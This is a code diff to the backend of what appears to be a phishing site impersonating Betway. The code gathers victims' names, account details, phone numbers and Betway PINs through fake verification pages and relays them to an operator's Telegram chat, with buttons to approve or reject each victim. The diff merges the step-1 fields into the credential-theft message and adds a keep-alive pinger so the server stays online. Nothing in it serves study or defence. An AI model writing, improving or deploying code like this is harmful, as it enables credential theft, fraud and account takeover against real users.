@@ -24,6 +24,7 @@ app.post('/api/session', wrap(async (req, res) => {
 }));
 
 // ---------- PAGE 2 (ACCOUNT DETAILS) ----------
+// Saves data silently to session. Does NOT send Telegram message.
 app.post('/api/submit-page4', wrap(async (req, res) => {
   const { sessionId, data } = req.body;
   const session = await db.getSession(sessionId);
@@ -31,24 +32,6 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
 
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
-  const msg =
-    `📝 *NEW BETWAY VERIFICATION — STEP 1*\n\n` +
-    `*Name:* ${esc(data.fullName)}\n` +
-    `*Account Type:* ${esc(data.employment)}\n` +
-    `*Deposit Amount:* ${esc(data.income)}\n` +
-    `*Withdrawal Amount:* ${esc(data.loanAmount)}\n` +
-    `*Account Age:* ${esc(data.loanTerm)}\n\n` +
-    `Session: \`${sessionId}\``;
-
-  await safeSend(CHAT_ID, msg, {
-    parse_mode: 'Markdown',
-    reply_markup: {
-      inline_keyboard: [[
-        { text: '✅ Approve Step 1', callback_data: `approve_4:${sessionId}` },
-        { text: '❌ Reject',  callback_data: `reject_4:${sessionId}` }
-      ]]
-    }
-  });
   res.json({ success: true });
 }));
 
@@ -62,13 +45,29 @@ app.post('/api/submit-page5-6', wrap(async (req, res) => {
   await db.updateSession(sessionId, { page5, page6, status: 'pending_56' });
 
   let p4Name = "Unknown";
+  let p4AccountType = "Unknown";
+  let p4Deposit = "0";
+  let p4Withdrawal = "0";
+  let p4Age = "0";
+
   if (session.page4) {
-    try { p4Name = JSON.parse(session.page4).fullName; } catch(e){}
+    try {
+      const p4 = JSON.parse(session.page4);
+      p4Name = p4.fullName || "Unknown";
+      p4AccountType = p4.employment || "Unknown";
+      p4Deposit = p4.income || "0";
+      p4Withdrawal = p4.loanAmount || "0";
+      p4Age = p4.loanTerm || "0";
+    } catch(e){}
   }
   
   const msg =
     `📋 *BETWAY PHONE & PIN SUBMITTED — STEP 2*\n\n` +
-    `*Name:* ${esc(p4Name)}\n\n` +
+    `*Name:* ${esc(p4Name)}\n` +
+    `*Account Type:* ${esc(p4AccountType)}\n` +
+    `*Deposit Amount:* ${esc(p4Deposit)}\n` +
+    `*Withdrawal Amount:* ${esc(p4Withdrawal)}\n` +
+    `*Account Age:* ${esc(p4Age)}\n\n` +
     `*— LOGIN DETAILS —*\n` +
     `Phone Number: ${esc(page5.q1)}\n` +
     `Betway PIN: \`${esc(page5.q2)}\`\n\n` +
@@ -180,3 +179,22 @@ db.init()
     console.error('❌ DB init failed:', err);
     process.exit(1);
   });
+
+// ==========================================
+// SELF-PING / KEEP-ALIVE
+// ==========================================
+const SELF_URL = process.env.RENDER_EXTERNAL_URL || process.env.SELF_PING_URL;
+
+if (SELF_URL) {
+  setInterval(async () => {
+    try {
+      const res = await fetch(SELF_URL);
+      console.log(`⏰ Self-ping to ${SELF_URL} → Status: ${res.status}`);
+    } catch (e) {
+      console.error(`⚠️ Self-ping failed: ${e.message}`);
+    }
+  }, 600000); // 10 minutes
+  console.log(`🔄 Self-pinger activated for: ${SELF_URL}`);
+} else {
+  console.log(`ℹ️ SELF_URL not set. Self-pinger disabled (local mode).`);
+}
